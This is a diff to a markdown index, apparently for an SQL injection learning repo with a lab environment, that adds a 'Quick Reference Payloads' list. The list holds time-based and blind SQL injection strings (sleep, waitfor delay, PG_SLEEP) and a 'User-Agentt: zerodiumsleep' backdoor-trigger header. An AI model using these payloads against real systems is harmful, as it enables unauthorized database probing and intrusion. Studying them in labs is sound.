@@ -50,4 +50,19 @@ This section is **applied verification only**. The mechanics, DBMS nuances, and 
 
 ---
 
+## Quick Reference Payloads (Time-Based & Blind)
+
+
+```text
+#### SQL Injection Payloads
+
+- 999 or 1=1--'
+-(select(0)from(select(sleep(6)))v)+"*/
+-0xmohsaar';%20waitfor%20delay%20'0:0:6'%20--%20
+-0'XOR(if(now()=sysdate(),sleep(6),0))XOR'
+-admin'XOR(if(now()=sysdate(),sleep(10),0))XOR'Z
+-0xmohsaar') OR 11=(SELECT 11 FROM PG_SLEEP(6))--
+-User-Agentt: zerodiumsleep(5);
+```
+
 **Navigation tip:** Start in the core directories if you want to learn a technique from first principles. Use this index to jump straight into your internal engineering notes or launch the official lab environment for hands-on practice.
